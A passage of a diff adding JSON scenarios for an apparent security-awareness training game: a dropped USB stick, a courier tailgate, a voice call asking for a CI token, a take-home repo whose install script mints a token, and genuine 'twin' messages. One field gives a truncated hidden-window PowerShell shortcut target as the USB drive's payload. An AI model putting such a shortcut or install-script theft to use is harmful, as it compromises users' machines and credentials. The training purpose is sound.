+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "label.text",
+                "label": "Label",
+                "value": "Salary review {{now.fiscal_quarter}} – Confidential"
+              },
+              {
+                "key": "verify.1",
+                "label": "Lost property log (reception)",
+                "value": "No USB drive reported lost today."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Found drives come to us unopened; we check them on a separate machine."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "label.text",
+                "find": "Confidential",
+                "note": "No owner's name, only a label that invites a look."
+              }
+            ],
+            "records": [],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              },
+              {
+                "name": "Reception",
+                "number": "555-0110"
+              }
+            ],
+            "files": [
+              {
+                "name": "Salary review",
+                "size": "32 GB",
+                "folder": "/",
+                "kind": "removable media"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Thanks for bringing it straight here. We'll check it away from the network."
+              }
+            ],
+            "actions": [
+              {
+                "id": "plug-mine",
+                "control": "world.plug.in",
+                "arg": "my-pc",
+                "choiceKey": "a",
+                "label": "Plug into my PC",
+                "lines": []
+              },
+              {
+                "id": "plug-spare",
+                "control": "world.plug.in",
+                "arg": "spare-pc",
+                "choiceKey": "b",
+                "label": "Try the spare PC",
+                "lines": []
+              },
+              {
+                "id": "take-it",
+                "control": "world.takeTo.it",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Take to IT",
+                "lines": []
+              },
+              {
+                "id": "hand-it",
+                "control": "world.hand.over",
+                "arg": "it",
+                "choiceKey": "c",
+                "label": "Hand it over",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Plug it into my PC to find the owner.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Plug it into the spare PC in the printer bay first.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Take it to IT unopened and hand it over.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-registry-maintainer-2fa-twin",
+      "slot": null,
+      "record": {
+        "id": "software-engineer-registry-maintainer-2fa-twin",
+        "isAttack": false,
+        "difficulty": "medium",
+        "title": "Update your 2FA or be locked",
+        "debrief": "Real: the sender was packagehub.example.com and the settings page showed the same notice. Habit: do it from your bookmark, as you did.",
+        "setting": "{{now.weekday}}, 10:40. You maintain two of the team's public packages.",
+        "message": "The package registry asks you to update two-factor authentication.",
+        "beats": [
+          {
+            "when": "10:40",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "PackageHub Support — Update your two-factor authentication",
+            "artifact": {
+              "from": "PackageHub Support",
+              "replyTo": "",
+              "subject": "Update your two-factor authentication",
+              "body": "Hi {{player.first_name}},\n\nAs part of a registry-wide security review, maintainer accounts must update their two-factor authentication. Accounts that are not updated within 48 hours will be locked and their packages frozen.\n\n[Update two-factor authentication]\n\nPackageHub Support",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "support@packagehub.example.com"
+              },
+              {
+                "key": "link.update",
+                "label": "Link target",
+                "value": "https://packagehub.example.com/settings/2fa"
+              },
+              {
+                "key": "verify.1",
+                "label": "PackageHub settings (bookmark)",
+                "value": "Action needed: add a security key within 48 hours."
+              },
+              {
+                "key": "verify.2",
+                "label": "Chat with the platform team",
+                "value": "Platform: Yes, PackageHub is requiring keys for maintainers this week."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "sender.address",
+                "find": "packagehub.example.com",
+                "note": "The registry's own domain."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "packagehub",
+                "title": "PackageHub settings",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://packagehub.example.com/settings/2fa"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "packages",
+                "id": "PKG-maintainers",
+                "title": "Team public packages: maintainer security",
+                "status": "Review due",
+                "fields": [
+                  {
+                    "key": "packages",
+                    "value": "2 public packages"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "confirmKey",
+                    "value": "Confirm key added"
+                  }
+                ]
+              }
+            ],
+            "contacts": [],
+            "page": {
+              "template": "portal",
+              "title": "PackageHub · Two-factor authentication",
+              "url": "https://packagehub.example.com/settings/2fa",
+              "siteName": "PackageHub",
+              "primaryButton": "Add security key",
+              "secondaryButton": "Save recovery codes",
+              "fields": [
+                {
+                  "label": "Two-factor",
+                  "value": "App codes only. Action needed: add a security key within 48 hours"
+                },
+                {
+                  "label": "Last change",
+                  "value": "3 months ago"
+                },
+                {
+                  "key": "actionId",
+                  "value": "add-security-key"
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "it",
+                "says": "It's real. Do it from the bookmark."
+              }
+            ],
+            "actions": [
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report to security",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Block this sender",
+                "lines": []
+              },
+              {
+                "id": "add-key",
+                "control": "browser.page.action",
+                "arg": "add-security-key",
+                "choiceKey": "b",
+                "label": "Add security key",
+                "lines": []
+              },
+              {
+                "id": "confirm",
+                "control": "work.action",
+                "arg": "PKG-maintainers.confirmKey",
+                "choiceKey": "b",
+                "label": "Confirm key added",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the email and block the sender.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Add a key, confirm in the register.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-recruiter-test-text-twin",
+      "slot": null,
+      "record": {
+        "id": "software-engineer-recruiter-test-text-twin",
+        "isAttack": false,
+        "difficulty": "low",
+        "title": "The 10-minute skills check",
+        "debrief": "Real: Casey was in your contacts and the link went to talentbridge.example.com, which you'd emailed for a week. Habit: check, then go ahead, as you did.",
+        "setting": "{{now.weekday}}, 10:50. Your personal phone buzzes during code review.",
+        "message": "A recruiter texts about a remote role with a quick test.",
+        "beats": [
+          {
+            "when": "10:50",
+            "host": "mobile.sms",
+            "medium": "SMS",
+            "trigger": "Phone",
+            "notification": "555-0148 — Hi {{player.first_name}}, Casey from TalentBridge",
+            "artifact": {
+              "from": "555-0148",
+              "replyTo": "",
+              "subject": "",
+              "body": "Hi {{player.first_name}}, Casey from TalentBridge. Your profile fits a remote Staff Engineer role, $250k. Quick 10-minute skills check before we talk: https://talentbridge.example.com/t/8f2",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "555-0148",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "link",
+                "label": "Link target",
+                "value": "https://talentbridge.example.com/t/8f2"
+              },
+              {
+                "key": "verify.1",
+                "label": "Your email: TalentBridge",
+                "value": "TalentBridge: a week of emails with Casey from talentbridge.example.com."
+              },
+              {
+                "key": "verify.2",
+                "label": "Your contacts",
+                "value": "Casey (TalentBridge), 555-0148."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "link",
+                "find": "talentbridge.example.com",
+                "note": "The recruiter's own domain."
+              }
+            ],
+            "records": [],
+            "contacts": [
+              {
+                "name": "Casey (TalentBridge)",
+                "number": "555-0148"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "You know this recruiter. Fine."
+              }
+            ],
+            "actions": [
+              {
+                "id": "report",
+                "control": "sms.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report text",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "sms.block",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Block number",
+                "lines": []
+              },
+              {
+                "id": "tap",
+                "control": "sms.link.tap",
+                "arg": "talentbridge",
+                "choiceKey": "b",
+                "label": "Open link",
+                "lines": []
+              },
+              {
+                "id": "book",
+                "control": "sms.reply.send",
+                "arg": "friday",
+                "choiceKey": "b",
+                "label": "Friday works",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the text and block the number.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Tap the link and reply to book.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-courier-server-room",
+      "slot": "E",
+      "record": {
+        "id": "universal-courier-server-room",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "The part for the server closet",
+        "debrief": "Tell: no ticket and no booked delivery behind a confident courier. Lever: helpfulness. Habit: deliveries stop at reception; check the visitor log and call IT on the directory number, not the slip. Real case: in 2026 the FBI warned that Silent Ransom Group sent people into offices to steal data.",
+        "setting": "{{now.weekday}}, 11:00. You are near the glass door to the lift landing.",
+        "message": "A courier at the glass door has a delivery for IT.",
+        "beats": [
+          {
+            "when": "11:00",
+            "host": "lobbyDoor",
+            "medium": "DOOR_VISITOR",
+            "trigger": "Door",
+            "notification": "Someone is at the glass door to the lift landing",
+            "artifact": {
+              "from": "",
+              "replyTo": "",
+              "subject": "Delivery for IT",
+              "body": "A courier holds up a box and a delivery slip.",
+              "finePrint": "",
+              "attachment": "Delivery slip",
+              "senderPhoneOrHandle": "555-0172",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Marco Vela",
+              "jobTitle": "Courier, Birchstone Logistics",
+              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "slip",
+                "label": "Delivery slip",
+                "value": "Birchstone Logistics · INC-48213 · Deliver to: server room · Contact 555-0172"
+              },
+              {
+                "key": "verify.1",
+                "label": "Visitor log",
+                "value": "No courier or IT delivery booked today."
+              },
+              {
+                "key": "verify.2",
+                "label": "IT ticket page",
+                "value": "No ticket INC-48213."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "slip",
+                "find": "server room",
+                "note": "Deliveries go to reception, never past the door."
+              },
+              {
+                "field": "slip",
+                "find": "INC-48213",
+                "note": "Check the number on the IT ticket page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "it-tickets",
+                "title": "IT tickets",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://support.{{org.domain}}/"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              },
+              {
+                "name": "Reception",
+                "number": "555-0110"
+              }
+            ],
+            "dialogue": {
+              "start": "d1",
+              "nodes": [
+                {
+                  "id": "d1",
+                  "speaker": "Marco",
+                  "text": "Hi! Delivery for IT, a replacement network part. Ticket INC-48213. They said drop it in the server room.",
+                  "replies": [
+                    {
+                      "text": "Let's take it down to reception.",
+                      "action": "walk"
+                    },
+                    {
+                      "text": "Which ticket was that again?",
+                      "next": "d2"
+                    },
+                    {
+                      "text": "Sure, come through. It's on the left.",
+                      "action": "hold"
+                    }
+                  ]
+                },
+                {
+                  "id": "d2",
+                  "speaker": "Marco",
+                  "text": "INC-48213. I've got two more drops, so if you could badge me in, I'll be two minutes.",
+                  "replies": [
+                    {
+                      "text": "I'll ring the number on your slip.",
+                      "action": "dial-slip"
+                    },
+                    {
+                      "text": "OK, follow me.",
+                      "action": "hold"
+                    },
+                    {
+                      "text": "Let's go down to reception.",
+                      "action": "walk"
+                    }
+                  ]
+                }
+              ]
+            },
+            "verify": [],
+            "actions": [
+              {
+                "id": "hold",
+                "control": "world.door.hold",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Hold the door open",
+                "lines": [
+                  "Marco: Cheers! Server room's this way, yeah?"
+                ]
+              },
+              {
+                "id": "walk",
+                "control": "world.walk.reception",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Go to reception",
+                "lines": [
+                  "Marco: Fine, but I've got two more drops."
+                ]
+              },
+              {
+                "id": "shut",
+                "control": "world.door.close",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Shut the door",
+                "lines": []
+              },
+              {
+                "id": "dial-slip",
+                "control": "phone.dial",
+                "arg": "5550172",
+                "choiceKey": "c",
+                "label": "Call 555-0172",
+                "lines": [
+                  "Dispatch: Yep, that's our driver. Just let him up, thanks."
+                ]
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Hold the door and show the courier to the server closet.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Keep the door shut and walk them to reception.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Call the contact number on the delivery slip.",
+                "reaction": "Ringing…"
+              }
+            ]
+          },
+          {
+            "when": "+3m",
+            "host": "npc.approach",
+            "medium": "NPC_DIALOGUE",
+            "trigger": "Meeting",
+            "notification": "Marco catches up with you at reception",
+            "artifact": {
+              "from": "",
+              "replyTo": "",
+              "subject": "At reception",
+              "body": "Reception is busy with a visitor. Marco holds the box out to you.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Marco Vela",
+              "jobTitle": "Courier, Birchstone Logistics",
+              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "verify.1",
+                "label": "Visitor log",
+                "value": "No courier or IT delivery booked today."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "No ticket INC-48213 and no part on order."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "body",
+                "find": "box",
+                "note": "No ticket, no booking, and still it must reach the server closet."
+              }
+            ],
+            "records": [],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "dialogue": {
+              "start": "r1",
+              "nodes": [
+                {
+                  "id": "r1",
+                  "speaker": "Marco",
+                  "text": "It has to be in the server room by twelve or their outage drags on. Can you sign and take it up?",
+                  "replies": [
+                    {
+                      "text": "Fine, I'll take it up myself.",
+                      "action": "carry"
+                    },
+                    {
+                      "text": "Reception will hold it for IT.",
+                      "action": "leave"
+                    },
+                    {
+                      "text": "I'll sign, and IT can collect it from me.",
+                      "action": "sign"
+                    }
+                  ]
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "it",
+                "says": "We haven't ordered anything. Please keep the box at reception."
+              }
+            ],
+            "actions": [
+              {
+                "id": "leave",
+                "control": "world.parcel.leaveReception",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Leave at reception",
+                "lines": []
+              },
+              {
+                "id": "back",
+                "control": "world.walk.away",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Head back upstairs",
+                "lines": []
+              },
+              {
+                "id": "carry",
+                "control": "world.parcel.carryIt",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Carry it upstairs myself",
+                "lines": []
+              },
+              {
+                "id": "sign",
+                "control": "world.parcel.sign",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Sign and keep it for IT",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Leave it at reception and head back up.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Carry the parcel up to the server closet myself.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Sign for it and keep it at my desk for IT.",
+                "reaction": ""
+              }
+            ],
+            "condition": {
+              "after": "previous",
+              "choiceKeys": [
+                "b"
+              ]
+            }
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-devops-key-call",
+      "slot": "C",
+      "record": {
+        "id": "software-engineer-devops-key-call",
+        "isAttack": true,
+        "difficulty": "high",
+        "title": "The token for the release",
+        "debrief": "Tell: none on the call; caller ID was spoofed. Lever: helpfulness. Habit: never share a secret by voice; call back on the directory line and use a vault request. Real case: in 2023 an attacker cloned an IT employee's voice to talk a Retool employee into handing over an MFA code.",
+        "setting": "{{now.weekday}}, 11:15. It's release day and you're the platform on-call.",
+        "message": "A DevOps colleague calls asking for the CI deploy token.",
+        "beats": [
+          {
+            "when": "11:15",
+            "host": "deskPhone",
+            "medium": "PHONE_CALL",
+            "trigger": "Phone",
+            "notification": "Incoming call: Dana Ortiz (DevOps)",
+            "artifact": {
+              "from": "Dana Ortiz (DevOps)",
+              "replyTo": "",
+              "subject": "",
+              "body": "",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "555-0137",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Dana Ortiz",
+              "jobTitle": "DevOps engineer (as heard)",
+              "appearance": "Voice only. Calm, a bit hurried, release-day noise behind.",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "caller",
+                "label": "Caller ID",
+                "value": "Dana Ortiz (DevOps) · 555-0137"
+              },
+              {
+                "key": "verify.1",
+                "label": "Vault access requests",
+                "value": "No pending requests from Dana."
+              },
+              {
+                "key": "verify.2",
+                "label": "Dana's directory line, 555-0137 (you dial)",
+                "value": "Dana: I'm in a planning meeting and haven't called anyone."
+              }
+            ],
+            "inspect": [],
+            "records": [
+              {
+                "app": "work",
+                "table": "vault",
+                "id": "VAULT-ci-deploy",
+                "title": "Secret: ci-deploy token",
+                "status": "Active",
+                "fields": [
+                  {
+                    "key": "owner",
+                    "value": "Platform (your team)"
+                  },
+                  {
+                    "key": "approver today",
+                    "value": "You (release on-call)"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "reveal",
+                    "value": "Reveal the secret"
+                  },
+                  {
+                    "key": "shareLink",
+                    "value": "Create one-time link"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Dana Ortiz (DevOps)",
+                "number": "555-0137"
+              }
+            ],
+            "dialogue": {
+              "start": "d1",
+              "nodes": [
+                {
+                  "id": "d1",
+                  "speaker": "Dana",
+                  "text": "Hey {{player.first_name}}, Dana from DevOps. The release pipeline's failing at deploy; the CI token rotated and my vault access is stuck. Can you pull ci-deploy for me?",
+                  "replies": [
+                    {
+                      "text": "What's failing exactly?",
+                      "next": "d2"
+                    },
+                    {
+                      "text": "I'll call you back on your line.",
+                      "action": "hangup"
+                    },
+                    {
+                      "text": "Can I send you a one-time link instead?",
+                      "action": "link"
+                    }
+                  ]
+                },
+                {
+                  "id": "d2",
+                  "speaker": "Dana",
+                  "text": "The rollback window closes at 11:30. Whatever's fastest, honestly.",
+                  "replies": [
+                    {
+                      "text": "I'll send a one-time link.",
+                      "action": "link"
+                    },
+                    {
+                      "text": "Reading it now.",
+                      "action": "reveal"
+                    },
+                    {
+                      "text": "Calling you straight back.",
+                      "next": "d3"
+                    }
+                  ]
+                },
+                {
+                  "id": "d3",
+                  "speaker": "Dana",
+                  "text": "OK, but quick. I'm on the bridge call.",
+                  "replies": [
+                    {
+                      "text": "Calling you back now.",
+                      "action": "hangup"
+                    },
+                    {
+                      "text": "Never mind, here it is.",
+                      "action": "reveal"
+                    }
+                  ]
+                },
+                {
+                  "id": "bye",
+                  "speaker": "Dana",
+                  "text": "Thanks.",
+                  "replies": []
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "it",
+                "says": "Not Dana. Don't share it; we're watching the pipeline."
+              }
+            ],
+            "actions": [
+              {
+                "id": "reveal",
+                "control": "work.action",
+                "arg": "VAULT-ci-deploy.reveal",
+                "choiceKey": "a",
+                "label": "Reveal the secret",
+                "lines": []
+              },
+              {
+                "id": "link",
+                "control": "work.action",
+                "arg": "VAULT-ci-deploy.shareLink",
+                "choiceKey": "c",
+                "label": "Create one-time link",
+                "lines": []
+              },
+              {
+                "id": "hangup",
+                "control": "phone.hangup",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Hang up",
+                "lines": []
+              },
+              {
+                "id": "tell-sec",
+                "control": "chat.reply.send",
+                "arg": "thread:security",
+                "choiceKey": "b",
+                "label": "ci-deploy call",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Reveal the token in the vault and read it out.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Hang up and tell security in chat.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Send a one-time link instead of reading it out.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-take-home-repo-twin",
+      "slot": null,
+      "record": {
+        "id": "software-engineer-take-home-repo-twin",
+        "isAttack": false,
+        "difficulty": "medium",
+        "title": "The take-home that runs itself",
+        "debrief": "Real: Priya was on your calendar yesterday and package.json ran nothing on install. Habit: check the install scripts, then do the task, as you did.",
+        "setting": "{{now.weekday}}, 11:30. Your morning standup just ended.",
+        "message": "A recruiter sends a take-home coding task as a zip.",
+        "beats": [
+          {
+            "when": "11:30",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "Priya Nair — Take-home for the Staff Platform Engineer role",
+            "artifact": {
+              "from": "Priya Nair",
+              "replyTo": "",
+              "subject": "Take-home for the Staff Platform Engineer role",
+              "body": "Hi {{player.first_name}},\n\nGreat speaking yesterday. Attached is the take-home for the Staff Platform Engineer role. Unzip it, run npm install and npm start, then fix the failing test. Most people finish in about 90 minutes. Reply when you're done and we'll book the final round.\n\nBest,\nPriya Nair\nTalent Partner",
+              "finePrint": "",
+              "attachment": "take-home.zip",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "priya.nair@{{org.domain}}"
+              },
+              {
+                "key": "pkg.scripts",
+                "label": "package.json, scripts (open in viewer)",
+                "value": "\"scripts\": { \"start\": \"node src/server.js\", \"test\": \"jest\" }  ·  no install scripts"
+              },
+              {
+                "key": "verify.1",
+                "label": "Your calendar, yesterday",
+                "value": "Yesterday 16:00: internal mobility chat with Priya Nair."
+              },
+              {
+                "key": "verify.2",
+                "label": "Chat with security",
+                "value": "Security: Priya's on the talent team. Go ahead."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "pkg.scripts",
+                "find": "no install scripts",
+                "note": "Nothing runs on install."
+              }
+            ],
+            "records": [],
+            "contacts": [],
+            "files": [
+              {
+                "name": "package.json",
+                "size": "1 KB",
+                "folder": "take-home.zip/",
+                "kind": "JSON"
+              },
+              {
+                "name": "src/server.js",
+                "size": "6 KB",
+                "folder": "take-home.zip/",
+                "kind": "JavaScript"
+              },
+              {
+                "name": "test/server.test.js",
+                "size": "3 KB",
+                "folder": "take-home.zip/",
+                "kind": "JavaScript"
+              },
+              {
+                "name": "README.md",
+                "size": "2 KB",
+                "folder": "take-home.zip/",
+                "kind": "Markdown"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Internal talent team. It's fine."
+              }
+            ],
+            "actions": [
+              {
+                "id": "report-file",
+                "control": "files.report",
+                "arg": "take-home.zip",
+                "choiceKey": "a",
+                "label": "Report zip to IT",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "run",
+                "control": "run.execute",
+                "arg": "npm install",
+                "choiceKey": "b",
+                "label": "Run npm install",
+                "lines": []
+              },
+              {
+                "id": "start",
+                "control": "mail.reply.send",
+                "arg": "starting",
+                "choiceKey": "b",
+                "label": "Starting today.",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the zip and the email to security.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Check scripts, then run npm install.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "software-engineer-admin-pc-alert",
+      "slot": "F",
+      "record": {
+        "id": "software-engineer-admin-pc-alert",
+        "isAttack": true,
+        "difficulty": "high",
+        "title": "The token you didn't make",
+        "debrief": "Tell: a token created from Node.js on your laptop at 10:02, by the take-home. Lever: urgency. Habit: revoke tokens you didn't create and tell security. Real case: CISA's 2025 npm alert: stolen developer tokens were used to publish poisoned packages.",
+        "setting": "{{now.weekday}}, 11:40. You're back from the release call.",
+        "message": "A notice pops up on your PC.",
+        "beats": [
+          {
+            "when": "11:40",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "CodeHost — A new personal access token was added",
+            "artifact": {
+              "from": "CodeHost",
+              "replyTo": "",
+              "subject": "A new personal access token was added",
+              "body": "A new personal access token was added to your account.\n\nTokens with workflow scope can push to protected branches. Unreviewed tokens stay active.\n\n[Review token]   [Keep]   [Revoke]",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "token.created",
+                "label": "Token details: created from",
+                "value": "Node.js on your laptop, 10:02 (take-home/scripts/prepare.js)"
+              },
+              {
+                "key": "verify.1",
+                "label": "Change calendar",
+                "value": "No changes scheduled for your account today."
+              },
+              {
+                "key": "verify.2",
+                "label": "Security on-call, 555-0105 (you dial)",
+                "value": "Security: That token was minted from your laptop by Node. Revoke it."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "token.created",
+                "find": "prepare.js",
+                "note": "Created by the take-home's install script, not by you."
+              }
+            ],
+            "records": [
+              {
+                "app": "work",
+                "table": "codehost",
+                "id": "token-ci-cache",
+                "title": "Token 'ci-cache' (repo, workflow)",
+                "status": "Active",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "keep",
+                    "value": "Keep token"
+                  },
+                  {
+                    "key": "revoke",
+                    "value": "Revoke token"
+                  },
+                  {
+                    "key": "revokeAll",
+                    "value": "Revoke all my tokens"
+                  },
+                  {
+                    "key": "changePassword",
+                    "value": "Change password"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Security on-call",
+                "number": "555-0105"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Not yours. Revoke it and leave the laptop on."
+              }
+            ],
+            "actions": [
+              {
+                "id": "keep",
+                "control": "work.action",
+                "arg": "token-ci-cache.keep",
+                "choiceKey": "a",
+                "label": "Keep token",
+                "lines": []
+              },
+              {
+                "id": "password",
+                "control": "work.action",
+                "arg": "token-ci-cache.changePassword",
+                "choiceKey": "b",
+                "label": "Change password",
+                "lines": []
+              },
+              {
+                "id": "revoke",
+                "control": "work.action",
+                "arg": "token-ci-cache.revoke",
+                "choiceKey": "c",
+                "label": "Revoke token",
+                "lines": []
+              },
+              {
+                "id": "tell-sec",
+                "control": "chat.reply.send",
+                "arg": "thread:security",
+                "choiceKey": "c",
+                "label": "Not my token",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Keep it; it's probably from a tool I set up.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Change my password and carry on.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Revoke the token and tell security in chat.",
+                "reaction": ""
+              }
+            ],
+            "condition": {
+              "after": "A4",
+              "choiceKeys": [
+                "a"
+              ]
+            }
+          },
+          {
+            "when": "11:40",
+            "host": "pc.files",
+            "medium": "PC_FILES",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Endpoint Protection — 1 item from drive E: was quarantined",
+            "artifact": {
+              "from": "",
+              "replyTo": "",
+              "subject": "Drive E: (Salary review)",
+              "body": "The drive you plugged in earlier is still connected. A new file has appeared next to the salary sheet.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "file.type",
+                "label": "Type",
+                "value": "Shortcut (.lnk), 2 KB"
+              },
+              {
+                "key": "file.target",
+                "label": "Target",
+                "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden …"
+              },
+              {
+                "key": "verify.1",
+                "label": "{{org.name}} protection history",
+                "value": "Quarantined: update.vbs from E:, 10:31. One process still active."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100 (you dial)",
+                "value": "We see your PC calling out since 10:31. Leave it on; we're isolating it."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "file.type",
+                "find": "Shortcut",
+                "note": "Not a PDF: a shortcut that runs a program."
+              }
+            ],
+            "records": [],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "files": [
+              {
+                "name": "Salary review.xlsx",
+                "size": "18 KB",
+                "folder": "E:/",
+                "kind": "file"
+              },
+              {
+                "name": "Salary review (safe copy).pdf.lnk",
+                "size": "2 KB",
+                "folder": "E:/",
+                "kind": "shortcut"
+              }
+            ],
+            "verify": [],
+            "actions": [
+              {
+                "id": "eject",
+                "control": "files.eject",
+                "arg": "",
+                "choiceKey": "a",
